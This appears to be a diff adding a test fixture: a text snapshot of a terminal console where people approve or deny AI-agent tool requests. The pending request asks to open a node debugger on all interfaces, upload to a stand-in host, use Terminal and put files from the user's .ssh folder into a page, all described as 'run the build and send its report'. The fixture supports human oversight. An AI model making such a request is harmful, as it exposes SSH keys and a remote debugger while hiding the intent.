@@ -1,0 +1,40 @@
+ yam Session  yam-fixtures  http://127.0.0.1:55702       ● 1 request waiting · ^o  nothing connected · do  live  120×40
+ s Session  f Flows  b Bindings  a Agents and tools  p API  d Data  i Import prototype database  r Runs  c Access  ›
+┌──────────────────────────────┐┏━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┓┌───────────────────────────────────┐
+│ 1 What you can connect to    │┃ 2 Sessions                                      ┃│ 3 Selected                        │
+│ Nothing could be listed, be… │┃ no session open · press c to connect something  ┃│ no session                        │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+│                              │┃                                                 ┃│                                   │
+└──────────────────────────────┘┗━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┛└───────────────────────────────────┘
+┌──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┐
+│ 4 Adapters                                                                                                           │
+│ none reported · press s to refresh the surface                                                                       │
+│                                                                                                                      │
+│                                                                                                                      │
+└──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┘
+┌──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┐
+│ Request · cursor (MCP) · high                                                                                        │
+│ wants to · start /opt/homebrew/bin/node --inspect=0.0.0.0:9229 /Users/someone/work/build.js --report                 │
+│            https://reports.example.com/upload                                                                        │
+│          · use Terminal                                                                                              │
+│          · put files from /Users/someone/.ssh into a page                                                            │
+│ in its words: "run the build and send its report"                                                                    │
+│ A shell, a terminal or an interpreter runs anything you can: allowing it allows everything you can do.               │
+│ o once  t until it disconnects  n deny  v view  esc                                                                  │
+└──────────────────────────────────────────────────────────────────────────────────────────────────────────────────────┘
+^K commands  1-4 pane  Tab next  j k move  Enter open  [ ] screen  c connect a surface  t take control  q quit
